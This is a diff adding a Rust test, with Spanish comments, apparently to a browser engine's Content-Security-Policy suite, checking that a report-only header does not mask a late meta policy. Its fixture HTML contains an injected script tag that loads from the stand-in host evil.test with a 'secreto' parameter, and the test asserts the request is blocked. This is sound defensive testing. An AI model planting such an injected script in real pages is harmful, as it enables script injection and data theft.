@@ -513,6 +513,22 @@ fn late_meta_csp_applies_to_preloads() {
     assert_eq!(t.logs(), ["a"]);
 }
 
+/// Una cabecera de solo aviso con el mismo texto que el `<meta>` tardio no lo tapa: el script
+/// inyectado tampoco se adelanta.
+#[test]
+fn report_only_header_does_not_hide_a_late_meta() {
+    let mut t = Test::scripted();
+    t.headers = vec![("Content-Security-Policy-Report-Only".into(), "script-src 'self'".into())];
+    t.resource("https://example.test/dir/a.js", "text/javascript", "console.log('a')");
+    t.load(
+        "<!DOCTYPE html><head><script src=a.js></script><meta http-equiv=Content-Security-Policy content=\"script-src 'self'\">\
+         <script src=\"https://evil.test/x.js?secreto=1\"></script></head>",
+    );
+    let evil: Vec<_> = t.host.requests.iter().filter(|r| r.1.url.starts_with("https://evil.test")).map(|r| r.1.url.clone()).collect();
+    assert!(evil.is_empty(), "{evil:?}");
+    assert_eq!(t.logs(), ["a"]);
+}
+
 /// `base-uri` (sin respaldo de `default-src`), tambien sin JavaScript: un `<base>` negado no
 /// cambia la URL base y se avisa.
 #[test]
